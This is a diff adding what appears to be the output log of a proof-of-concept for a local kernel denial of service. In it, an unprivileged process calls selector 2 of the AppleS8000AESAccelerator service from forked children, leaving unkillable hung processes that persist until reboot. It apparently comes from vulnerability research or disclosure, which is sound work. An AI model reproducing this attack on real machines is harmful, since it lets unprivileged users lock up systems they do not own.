@@ -1,0 +1,35 @@
+=== AES Accelerator Kernel DoS PoC ===
+UID: 501, EUID: 501
+Mode: REPRODUCE
+Fork count: 3
+
+[1] Checking AppleS8000AESAccelerator accessibility...
+    Service opened successfully (type=0)
+[2] Testing selector 2 in parent process...
+    Result: 0x00000000 (SUCCESS)
+[3] Forking 3 child processes to trigger kernel hang...
+    Each child will call AES sel 2 — expected to hang in kernel
+    Waiting 15 seconds per child for hang detection...
+
+    Child 1: PID 44358 spawned
+    Child 1: HUNG after 15s — attempting SIGKILL...
+    Child 1: UNKILLABLE — stuck in uninterruptible kernel state
+    Child 2: PID 44359 spawned
+    Child 2: HUNG after 15s — attempting SIGKILL...
+    Child 2: UNKILLABLE — stuck in uninterruptible kernel state
+    Child 3: PID 44361 spawned
+    Child 3: HUNG after 15s — attempting SIGKILL...
+    Child 3: UNKILLABLE — stuck in uninterruptible kernel state
+
+=== RESULTS ===
+Children forked: 3
+Hung processes:  3
+Unkillable:      3
+
+[CONFIRMED] AES Accelerator kernel DoS is REPRODUCIBLE
+  - 3 unkillable zombie process(es) created from unprivileged
+  - These processes will persist until reboot
+  - Each holds a Mach port to the AES engine
+
+[4] Testing if AES is still usable after creating zombies...
+    AES sel 2 in parent after zombies: 0x00000000 (STILL WORKS)
